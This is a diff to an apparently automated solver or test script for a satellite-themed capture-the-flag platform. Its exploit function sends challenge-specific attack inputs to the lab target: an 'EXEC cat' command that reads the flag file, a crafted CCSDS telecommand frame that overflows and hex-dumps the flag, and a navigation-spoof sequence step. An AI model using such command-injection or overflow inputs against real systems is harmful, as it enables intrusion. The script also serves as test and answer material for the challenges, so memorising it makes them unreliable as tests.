@@ -63,7 +63,16 @@ def exploit(sock: socket.socket, family: str) -> str:
     if family == "ground-station":
         out = send(sock, "EXEC cat /tmp/satellite_flag.txt", 1.6)
     elif family == "ccsds-overflow":
-        out = send(sock, "TC 08 23 C1 00 FF FF", 1.6)
+        raw = send(sock, "TC 08 23 C1 00 FF FF", 1.6)
+        # 越界回显是 hex dump，flag 要解出来才是明文。
+        dump = re.search(r"dump \(hex\): ([0-9a-fA-F]+)", raw)
+        decoded = ""
+        if dump:
+            try:
+                decoded = bytes.fromhex(dump.group(1)).decode("utf-8", "ignore")
+            except ValueError:
+                decoded = ""
+        out = raw + "\n" + decoded
     elif family == "nav-spoof":
         out = send(sock, "EPH", 1.0)
         seq = int(re.search(r"EPH 2 seq=(\d+)", out).group(1))
@@ -100,9 +109,16 @@ def main() -> None:
     # GEO 对西安恒定可见，单程时延稳定，适合跑完整的横向移动链；
     # LEO 一次过境只有几分钟，SSH 式的三段操作经常做不完。
     catalog = api("/api/challenges")
+    satos = (api("/api/health") or {}).get("satos") or {}
+    # 已迁到 sat-os 容器的载荷族走 TT&C + 真 shell 的入口，总线命令族
+    # 不再适用；这里挑一颗仍由协议引擎承接的 GEO 星来测三舱链。
+    migrated = {"ground-station"} if satos.get("enabled") else set()
     candidates = [c for c in catalog
-                  if c["orbit"] == "geo" and c["family"] == "ground-station"]
-    assert candidates, "expected a GEO ground-station payload"
+                  if c["orbit"] == "geo" and c["family"] not in migrated
+                  and c.get("backend", "engine") != "tcp"]
+    assert candidates, "expected a GEO payload still served by the protocol engine"
+    # ccsds 的解法是定长帧构造，最稳；nav 依赖随机初值，容易在慢链路上超时。
+    candidates.sort(key=lambda c: 0 if c["family"] == "ccsds-overflow" else 1)
     slug, family = candidates[0]["slug"], candidates[0]["family"]
     api("/api/challenge", {"token": token, "slug": slug})
 
